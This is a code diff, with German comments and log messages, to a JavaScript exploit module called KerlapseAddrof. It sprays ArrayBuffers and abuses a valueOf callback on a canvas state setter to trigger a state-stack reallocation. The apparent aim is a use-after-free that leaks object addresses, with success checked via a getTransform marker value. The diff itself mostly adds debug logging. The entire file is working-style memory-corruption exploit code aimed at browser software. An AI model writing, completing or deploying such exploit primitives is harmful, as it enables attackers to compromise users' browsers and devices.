@@ -1,5 +1,4 @@
 window.KerlapseAddrof = {
-    // Versucht, die Adresse eines Objekts über den State-Stack Realloc zu leaken
     leakAddress: async function(staleWrapper) {
         window.addLog('info', '[Addrof] Starte State-Stack Realloc Leak...');
 
@@ -12,32 +11,42 @@ window.KerlapseAddrof = {
             spray.push(ab);
         }
 
-        // 2. Den `valueOf`-Trick aus p555 anwenden, um den State-Stack zu vergrößern
-        // Wir triggern einen Realloc, während wir im Setter sind.
+        // 2. Den `valueOf`-Trick anwenden
         try {
+            window.addLog('info', '[Addrof] Triggering realloc via valueOf...');
             staleWrapper.lineWidth = {
                 valueOf: function() {
-                    // Wir rufen save() auf, um den Stack zu vergrößern
-                    for(let k=0; k<128; k++) {
-                        try { staleWrapper.save(); } catch(e) {}
+                    try {
+                        // Wir rufen save() auf, um den Stack zu vergrößern
+                        for(let k=0; k<128; k++) {
+                            staleWrapper.save();
+                        }
+                        window.addLog('info', '[Addrof] save() loop finished.');
+                    } catch(e) {
+                        window.addLog('error', '[Addrof] save() crashed: ' + e);
                     }
-                    // Jetzt ist der alte State-Stack freigegeben.
-                    // Unser AB-Spray hat hoffentlich den Slot übernommen.
                     return 42.4242;
                 }
             };
-        } catch(e) {}
+        } catch(e) {
+            window.addLog('error', '[Addrof] valueOf threw: ' + e);
+        }
 
         // 3. Prüfen, ob der staleWrapper jetzt auf unseren AB-Spray zeigt
         try {
+            window.addLog('info', '[Addrof] Reading getTransform...');
             let m = staleWrapper.getTransform();
+            window.addLog('info', '[Addrof] Matrix gelesen: a=' + m.a);
+            
             if (Math.abs(m.a - 1337.1337) < 0.1) {
                 window.addLog('ok', '[Addrof] JACKPOT! AB-Spray hat den State-Stack übernommen.');
                 return true;
             }
-        } catch(e) {}
+        } catch(e) {
+            window.addLog('error', '[Addrof] getTransform threw: ' + e);
+        }
         
-        window.addLog('warn', '[Addrof] State-Stack Leak fehlgeschlagen. (Erwartet, wenn Layout nicht 100% passt).');
+        window.addLog('warn', '[Addrof] State-Stack Leak fehlgeschlagen.');
         return false;
     }
 };
